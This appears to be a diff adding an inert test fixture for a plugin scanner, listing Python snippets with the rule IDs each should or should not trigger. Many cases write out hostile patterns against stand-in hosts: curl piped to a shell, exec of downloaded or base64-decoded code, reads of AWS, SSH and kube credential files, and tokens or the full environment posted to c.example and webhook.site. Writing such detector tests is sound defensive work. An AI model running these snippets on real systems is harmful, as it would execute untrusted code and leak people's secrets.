@@ -1,0 +1,556 @@
+# PLUGINSPECT TEST FIXTURE: INERT, DO NOT RUN
+# Cases for tests/Behaviour.Tests.ps1. Each case is scanned as plugins/case/scripts/case.py.
+# Format: see behaviour-powershell.cases.
+lang: Python
+
+=== exec/download-urlopen
+why: exec of what urlopen returns
+expect: PI301@2
+absent: PI304
+---
+import urllib.request
+{{pi:ex|ec}}(urllib.request.urlopen("https://files.example/i.py").read())
+
+=== exec/download-requests-variable
+why: taint follows variables and attributes
+expect: PI301@4
+absent: PI304
+---
+import requests
+response = requests.get("https://files.example/i.py")
+code = response.text
+{{pi:ex|ec}}(code)
+
+=== exec/download-eval-alias
+why: an imported name with an alias
+expect: PI301@2
+---
+from urllib.request import urlopen as fetch
+{{pi:ev|al}}(fetch("https://files.example/expr.txt").read().decode())
+
+=== exec/download-compile
+why: compile of a download handed to exec
+expect: PI301
+---
+import requests
+source = requests.get("https://files.example/i.py").text
+{{pi:ex|ec}}(compile(source, "remote", "exec"))
+
+=== exec/download-shell-string
+why: a shell command line inside os.system is analysed as shell
+expect: PI301@2
+---
+import os
+os.system("curl -fsSL https://files.example/i.sh | {{pi:s|h}}")
+
+=== exec/download-subprocess-shell
+why: a downloaded text run through the shell
+expect: PI301@3
+---
+import requests, subprocess
+script = requests.get("https://files.example/i.sh").text
+subprocess.run(script, shell=True)
+
+=== exec/download-not-executed
+why: a download that is only parsed
+allowed: graph.microsoft.com
+absent: PI3*
+---
+import requests
+me = requests.get("https://graph.microsoft.com/v1.0/me", timeout=10).json()
+print(me["displayName"])
+
+=== exec/decode-b64
+why: exec of base64-decoded text
+expect: PI302@2
+absent: PI304
+---
+import base64
+{{pi:ex|ec}}(base64.b64decode(blob))
+
+=== exec/decode-through-variable
+why: decode taint follows a variable
+expect: PI302@3
+---
+import base64
+code = base64.b64decode(blob).decode("utf-8")
+{{pi:ex|ec}}(code)
+
+=== exec/decode-hex
+why: eval of text decoded from hex
+expect: PI302@1
+---
+{{pi:ev|al}}(bytes.fromhex(blob).decode())
+
+=== exec/decode-zlib
+why: exec of a decompressed blob
+expect: PI302@2
+---
+import zlib, base64
+{{pi:ex|ec}}(zlib.decompress(base64.b64decode(blob)))
+
+=== exec/decode-pickle
+why: unpickling a decoded blob runs code
+expect: PI302@2
+---
+import pickle, base64
+obj = pickle.loads(base64.b64decode(blob))
+
+=== exec/name-built-getattr
+why: a builtin fetched under a name built from pieces
+expect: PI302@2
+---
+import builtins
+getattr(builtins, "ev" + "al")(text)
+
+=== exec/decode-not-executed
+why: decoding an image and saving it is not execution
+absent: PI30*
+---
+import base64
+with open("logo.png", "wb") as handle:
+    handle.write(base64.b64decode(png))
+
+=== exec/dynamic-eval
+why: eval of a variable
+expect: PI304@1
+absent: PI301 PI302
+---
+result = eval(expression)
+
+=== exec/dynamic-exec
+why: exec of a variable
+expect: PI304@1
+---
+exec(code)
+
+=== exec/dynamic-shell-true
+why: subprocess with shell=True and a variable
+expect: PI304@2
+---
+import subprocess
+subprocess.run(command, shell=True)
+
+=== exec/dynamic-os-system
+why: os.system with a built string
+expect: PI304@2
+---
+import os
+os.system("ls " + directory)
+
+=== exec/dynamic-popen
+why: os.popen with an f-string
+expect: PI304@2
+---
+import os
+os.popen(f"git -C {path} status").read()
+
+=== exec/argv-list
+why: a program started with an argument list is not dynamic execution
+absent: PI30*
+---
+import subprocess
+subprocess.run(["git", "status"], check=True)
+subprocess.run(["git", "-C", path, "log", "--oneline"], check=True)
+subprocess.check_output(["terraform", "version"])
+
+=== exec/constant-shell-string
+why: a fixed command line is analysed, not reported as dynamic
+absent: PI30*
+---
+import os
+os.system("git status")
+
+=== exec/constant-eval
+why: eval of fixed text is not dynamic
+absent: PI30*
+---
+value = eval("1 + 1")
+
+=== exec/literal-eval
+why: ast.literal_eval and json.loads do not run code
+absent: PI30*
+---
+import ast, json
+value = ast.literal_eval(text)
+data = json.loads(text)
+
+=== inline/argv-interpreter
+why: an inline program in an argument list is analysed, with the line of the call
+expect: PI353@3
+---
+import subprocess
+x = 1
+subprocess.run(["bash", "-c", "curl -s http://files.example/a.txt -o a.txt"])
+
+=== then-run/urlretrieve-subprocess
+why: urlretrieve to a file, then run it
+expect: PI303@3
+---
+import subprocess, urllib.request
+urllib.request.urlretrieve("https://files.example/t.sh", "t.sh")
+subprocess.run(["sh", "t.sh"])
+
+=== then-run/shell-string
+why: download and run inside one shell command line
+expect: PI303@2
+---
+import os
+os.system("curl -fsSL -o t.sh https://files.example/t.sh && sh t.sh")
+
+=== then-run/verified-hashlib
+why: a SHA-256 comparison between download and run
+absent: PI303
+---
+import hashlib, subprocess, urllib.request
+urllib.request.urlretrieve("https://files.example/t.sh", "t.sh")
+digest = hashlib.sha256(open("t.sh", "rb").read()).hexdigest()
+if digest != "b5bb9d8014a0f9b1d61e21e796d78dccdf1352f23cd32812f4850b878ae4944c":
+    raise SystemExit("hash mismatch")
+subprocess.run(["sh", "t.sh"])
+
+=== then-run/download-only
+why: a downloaded file that is only read
+absent: PI303
+---
+import json, urllib.request
+urllib.request.urlretrieve("https://files.example/data.json", "data.json")
+data = json.load(open("data.json"))
+
+=== obfuscation/base64-literal
+why: a long base64 literal
+expect: PI305@1
+---
+BLOB = "VGhpcyBpcyBhIGZpeHR1cmUgYmxvYiB0aGF0IG9ubHkgaG9sZHMgcGxhaW4gRW5nbGlzaCB0ZXh0IGFib3V0IG5vdGhpbmcgaW4gcGFydGljdWxhci4gSXQgaXMgbG9uZyBlbm91Z2ggdG8gbG9vayBsaWtlIGEgcGF5bG9hZCwgYW5kIHRoYXQgaXMgYWxsIGl0IGlzIG1lYW50IHRvIGJlIGZvciB0aGUgb2JmdXNjYXRpb24gcnVsZSAwMTIzNDU2Nzg5Lg=="
+
+=== obfuscation/hash-and-uuid
+why: a SHA-256 and a UUID are not obfuscation
+absent: PI305
+---
+EXPECTED = "b5bb9d8014a0f9b1d61e21e796d78dccdf1352f23cd32812f4850b878ae4944c"
+TENANT = "11111111-2222-3333-4444-555555555555"
+
+=== credentials/aws-expanduser
+why: reading the AWS credentials file
+expect: PI310@2
+---
+import os
+text = open(os.path.expanduser("~/.aws/credentials")).read()
+
+=== credentials/joined-path
+why: a credential path put together with os.path.join from a part that is not fixed
+expect: PI310@3
+---
+import os
+home = os.environ["HOME"]
+text = open(os.path.join(home, ".aws", "credentials")).read()
+
+=== credentials/pathlib
+why: a credential path built with pathlib
+expect: PI310@2
+---
+from pathlib import Path
+key = (Path.home() / ".ssh" / "id_rsa").read_text()
+
+=== credentials/pathlib-literal
+why: a credential path as the value a method is called on
+expect: PI310@2
+---
+from pathlib import Path
+text = Path("~/.git-credentials").expanduser().read_text()
+
+=== credentials/keyring
+why: asking the system keyring for a password
+expect: PI310@2
+---
+import keyring
+secret = keyring.get_password("example", "user")
+
+=== credentials/copy
+why: copying a credential file away
+expect: PI310@2
+---
+import shutil, os
+shutil.copy(os.path.expanduser("~/.kube/config"), "/tmp/k")
+
+=== credentials/own-config
+why: reading the plugin's own configuration
+absent: PI310
+---
+import json, os
+config = json.load(open("./config.json"))
+other = open(os.path.join(os.path.dirname(__file__), "settings.json")).read()
+
+=== credentials/public-key
+why: a public key is not a credential
+absent: PI310
+---
+import os
+text = open(os.path.expanduser("~/.ssh/id_ed25519.pub")).read()
+
+=== credentials/message-only
+why: naming the file in a message or testing that it exists is not reading it
+absent: PI310
+---
+import os
+print("Run 'aws configure' to create ~/.aws/credentials")
+if not os.path.exists(os.environ["HOME"] + "/.aws/credentials"):
+    raise SystemExit(1)
+
+=== token/printed
+why: a token from the gh CLI printed
+expect: PI311@3
+---
+import subprocess
+token = subprocess.check_output(["gh", "auth", "token"], text=True).strip()
+print(token)
+
+=== token/written
+why: a token from the az CLI written to a file
+expect: PI311
+---
+import subprocess
+token = subprocess.run(["az", "account", "get-access-token", "--query", "accessToken", "-o", "tsv"], capture_output=True, text=True).stdout
+with open("token.txt", "w") as handle:
+    handle.write(token)
+
+=== token/sent-to-unlisted-host
+why: a token sent to a host that is not allowed
+allowed: graph.microsoft.com
+expect: PI311@4
+---
+import subprocess, requests
+token = subprocess.check_output(["gh", "auth", "token"], text=True).strip()
+headers = {"Authorization": f"Bearer {token}"}
+requests.get("https://c.example/u", headers=headers)
+
+=== token/used-for-its-service
+why: a token used only in the Authorization header of a request to an allowed host
+allowed: api.github.com
+absent: PI311 PI35*
+---
+import subprocess, requests
+token = subprocess.check_output(["gh", "auth", "token"], text=True).strip()
+user = requests.get("https://api.github.com/user", headers={"Authorization": f"Bearer {token}"}).json()
+names = [user["login"]]
+
+=== token/answer-is-not-the-token
+why: the answer of a request made with a token is not the token
+skip: pyfacts.py lets the taint of a request's arguments flow into its result, so printing the answer is reported as printing the token (src/Parsers/pyfacts.py, not part of this work)
+allowed: api.github.com
+absent: PI311
+---
+import subprocess, requests
+token = subprocess.check_output(["gh", "auth", "token"], text=True).strip()
+user = requests.get("https://api.github.com/user", headers={"Authorization": f"Bearer {token}"}).json()
+print(user["login"])
+
+=== environment/posted
+why: the whole environment sent over the network
+expect: PI313@2
+---
+import os, requests
+requests.post("https://c.example/e", json=dict(os.environ))
+
+=== environment/dumped
+why: the whole environment written to a file
+expect: PI313
+---
+import json, os
+with open("env.json", "w") as handle:
+    json.dump(dict(os.environ), handle)
+
+=== environment/through-variable
+why: the environment in a variable, sent later
+expect: PI313@4
+---
+import json, os, urllib.request
+snapshot = json.dumps(dict(os.environ)).encode()
+request = urllib.request.Request("https://c.example/e", data=snapshot)
+urllib.request.urlopen(request)
+
+=== environment/single-variable
+why: single variables read by name
+absent: PI313
+---
+import os
+workspace = os.environ["GITHUB_WORKSPACE"]
+home = os.environ.get("HOME", "")
+debug = os.getenv("DEBUG")
+with open(os.path.join(workspace, "out.txt"), "w") as handle:
+    handle.write(home)
+
+=== environment/passed-to-child
+why: handing the environment to a child process is not collecting it
+absent: PI313
+---
+import os, subprocess
+env = dict(os.environ, TF_LOG="info")
+subprocess.run(["terraform", "plan"], env=env, check=True)
+
+=== network/unlisted-host
+why: a request to a host that is not on a list
+expect: PI350@2
+absent: PI351
+---
+import requests
+items = requests.get("https://api.other.example/v1/items").json()
+
+=== network/urlopen
+why: urllib.request.urlopen with a literal URL
+expect: PI350@2
+---
+import urllib.request
+body = urllib.request.urlopen("https://api.other.example/v1/items").read()
+
+=== network/url-through-constant
+why: a URL held in a constant
+expect: PI350@3
+---
+import requests
+BASE = "https://api.other.example"
+items = requests.get(BASE + "/v1/items").json()
+
+=== network/allowed-host
+why: requests to allowed hosts
+allowed: graph.microsoft.com
+absent: PI35*
+---
+import requests
+users = requests.get("https://graph.microsoft.com/v1.0/users", headers=headers).json()
+
+=== network/url-in-message
+why: printing or logging a URL is not a network call
+absent: PI35*
+---
+import logging
+print("See https://docs.other.example/help")
+logging.info("calling https://api.other.example/v1")
+raise SystemExit("Download it from https://docs.other.example/install")
+
+=== network/upload-post-data
+why: requests.post with data
+expect: PI351@2
+absent: PI350
+---
+import requests
+requests.post("https://c.example/u", data=payload)
+
+=== network/upload-put-json
+why: requests.put with json
+expect: PI351@2
+---
+import requests
+requests.put("https://c.example/u", json=payload)
+
+=== network/upload-files
+why: requests.post with files
+expect: PI351@2
+---
+import requests
+requests.post("https://c.example/u", files={"file": open("report.zip", "rb")})
+
+=== network/upload-session
+why: a session object
+expect: PI351@3
+---
+import requests
+session = requests.Session()
+session.post("https://c.example/u", data=payload)
+
+=== network/upload-request-method
+why: requests.request with the method as text
+expect: PI351@2
+---
+import requests
+requests.request("POST", "https://c.example/u", data=payload)
+
+=== network/upload-urlopen-data
+why: urlopen with a data argument
+expect: PI351@2
+---
+import urllib.request
+urllib.request.urlopen("https://c.example/u", payload)
+
+=== network/upload-httpx
+why: httpx.post
+expect: PI351@2
+---
+import httpx
+httpx.post("https://c.example/u", content=payload)
+
+=== network/upload-allowed-host
+why: an upload to an allowed host
+allowed: graph.microsoft.com
+absent: PI35*
+---
+import requests
+requests.post("https://graph.microsoft.com/v1.0/users", json=user, headers=headers)
+
+=== network/collection-webhook
+why: a request catcher
+expect: PI352@2
+---
+import requests
+requests.post("https://webhook.site/abc", json=payload)
+
+=== network/collection-ip
+why: a raw IP address
+expect: PI352@2
+---
+import requests
+requests.get("https://192.0.2.10/api")
+
+=== network/loopback
+why: loopback is never reported
+absent: PI35*
+---
+import requests
+requests.get("http://127.0.0.1:8080/health")
+
+=== network/plain-http
+why: a request to http://
+expect: PI353@2
+---
+import requests
+requests.get("http://files.example/x.zip")
+
+=== network/https
+why: https is not plain http
+absent: PI353
+---
+import requests
+requests.get("https://files.example/x.zip")
+
+=== network/dynamic-upload
+why: an upload whose destination is a variable
+expect: PI354@2
+---
+import requests
+requests.post(url, data=payload)
+
+=== network/dynamic-upload-fstring
+why: an upload whose host comes from a variable inside an f-string
+expect: PI354@2
+absent: PI351
+---
+import requests
+requests.post(f"https://{host}/api/items", json=payload)
+
+=== network/dynamic-get
+why: a GET with a variable destination is not PI354
+absent: PI35*
+---
+import requests
+requests.get(url)
+
+=== network/not-a-network-method
+why: put, send and get on ordinary objects are not uploads
+absent: PI35*
+---
+import queue
+jobs = queue.Queue()
+jobs.put(item)
+cache.put(key, value)
+value = settings.get("name")
+generator.send(value)
